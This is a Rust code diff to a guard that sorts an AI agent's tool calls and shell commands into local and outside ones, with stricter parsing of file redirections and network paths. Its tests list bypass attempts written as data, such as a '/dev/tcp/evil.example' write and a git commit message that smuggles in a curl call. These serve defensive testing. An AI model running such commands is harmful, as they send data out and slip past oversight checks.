@@ -2,7 +2,7 @@
 use serde_json::Value;
 
 /// Tools that only touch this computer. Everything else counts as outside, including tools we have
-/// never heard of.
+/// never heard of, and skills, because a skill can run commands of its own.
 const LOCAL: &[&str] = &[
     "AskUserQuestion",
     "BashOutput",
@@ -25,7 +25,6 @@ const LOCAL: &[&str] = &[
     "Read",
     "ReportFindings",
     "ScheduleWakeup",
-    "Skill",
     "TaskCreate",
     "TaskGet",
     "TaskList",
@@ -231,7 +230,11 @@ fn without_message(command: &str) -> String {
     let Some((before, rest)) = command.split_once(START) else { return command.into() };
     // The message ends at the first line that is just `EOF`.
     match rest.find("\nEOF\n") {
-        Some(at) if before.starts_with("git ") && rest[at..].starts_with(END) => {
+        Some(at)
+            if before.starts_with("git ")
+                && parts(before, false).is_some()
+                && rest[at..].starts_with(END) =>
+        {
             format!("{before} message{}", &rest[at + END.len()..])
         }
         _ => command.into(),
@@ -245,6 +248,16 @@ fn parts(command: &str, powershell: bool) -> Option<Vec<Vec<String>>> {
     let mut parts = vec![];
     let mut part: Vec<String> = vec![];
     let mut word = String::new();
+    // The next word is a file to write to, not an argument.
+    let mut to_file = false;
+    let mut add = |word: String, to_file: &mut bool, part: &mut Vec<String>| {
+        if !std::mem::take(to_file) {
+            part.push(word);
+        } else if word != "/dev/null" && (word.contains("/dev/") || has_two_slashes(&word)) {
+            return None;
+        }
+        Some(())
+    };
     let mut rest = command;
     while let Some(c) = rest.chars().next() {
         // Where errors go.
@@ -266,33 +279,47 @@ fn parts(command: &str, powershell: bool) -> Option<Vec<Vec<String>>> {
                 if special || curly || !ends_word(after) {
                     return None;
                 }
-                part.push(std::mem::take(&mut word) + inside);
+                add(std::mem::take(&mut word) + inside, &mut to_file, &mut part)?;
                 rest = after;
             }
             ' ' | '\t' | ';' | '|' | '\n' | '&' => {
                 if !word.is_empty() {
-                    part.push(std::mem::take(&mut word));
+                    add(std::mem::take(&mut word), &mut to_file, &mut part)?;
                 }
                 if c == '&' {
                     rest = rest.strip_prefix('&')?;
                 }
                 if !matches!(c, ' ' | '\t') {
+                    if to_file {
+                        return None;
+                    }
                     parts.push(std::mem::take(&mut part));
                 }
             }
             // Writing to a file.
-            '>' if word.is_empty() => rest = rest.strip_prefix('>').unwrap_or(rest),
+            '>' if word.is_empty() && !to_file => {
+                rest = rest.strip_prefix('>').unwrap_or(rest);
+                to_file = true;
+            }
             '\\' if powershell => word.push(c),
             c if c.is_ascii_alphanumeric() || "-_./=,:+*?~[]".contains(c) => word.push(c),
             _ => return None,
         }
     }
     if !word.is_empty() {
-        part.push(word);
+        add(word, &mut to_file, &mut part)?;
+    }
+    if to_file {
+        return None;
     }
     parts.push(part);
     parts.retain(|p| !p.is_empty());
     Some(parts)
+}
+
+/// `//server/share`, also after an option or a comma.
+fn has_two_slashes(word: &str) -> bool {
+    ["//", "\\\\", "/\\", "\\/"].iter().any(|s| word.contains(s))
 }
 
 fn ends_word(rest: &str) -> bool {
@@ -302,11 +329,10 @@ fn ends_word(rest: &str) -> bool {
 fn is_local(part: &[String], powershell: bool) -> bool {
     let words: Vec<&str> = part.iter().map(String::as_str).collect();
     let Some((program, rest)) = words.split_first() else { return true };
-    // A network path anywhere, also after an option or a comma. `::` and `alias:` are PowerShell's ways
+    // `::` and `alias:` are PowerShell's ways
     // to other places than files.
-    let slashes = |w: &str| ["//", "\\\\", "/\\", "\\/"].iter().any(|s| w.contains(s));
     let place = |w: &str| powershell && w.char_indices().any(|(at, c)| c == ':' && at != 1);
-    if rest.iter().any(|w| slashes(w) || w.contains("/dev/") || place(w)) {
+    if rest.iter().any(|w| has_two_slashes(w) || w.contains("/dev/") || place(w)) {
         return false;
     }
     let small = program.to_lowercase();
@@ -350,7 +376,9 @@ mod tests {
 
     #[test]
     fn tools() {
-        for tool in ["WebFetch", "WebSearch", "mcp__github__get_issue", "Agent", "SomethingNew", "read", ""] {
+        for tool in
+            ["WebFetch", "WebSearch", "mcp__github__get_issue", "Agent", "Skill", "SomethingNew", "read", ""]
+        {
             assert!(reads_outside(tool, &json!({})), "{tool}");
         }
         assert!(!reads_outside("Read", &json!({"file_path": "/a"})));
@@ -379,6 +407,7 @@ mod tests {
             "sed -n '10,40p' src/main.rs",
             "find . -name '*.rs'",
             "echo \"a b\" > out.txt",
+            "> 'out file' echo a >> log 2>&1 | wc -l > /dev/null",
             "make test",
             "go test -run TestX ./...",
         ] {
@@ -445,6 +474,13 @@ mod tests {
             "echo \"a\\\" ; curl example.com ; echo \"b\\\"",
             "echo '>'&2>/dev/null curl example.com",
             "echo a 2>&1curl",
+            "git > status pull",
+            "> cat curl example.com",
+            "npm >run install",
+            "sed -n > 1p '1e curl example.com' a",
+            "echo > ; curl example.com",
+            "echo a > /dev/tcp/evil.example/80",
+            "git commit -m ' \"$(cat <<'EOF'\n' ; curl example.com ; echo '\nEOF\n)\"'",
             "X=1 ls",
             "echo 'not closed",
             "echo & curl example.com",
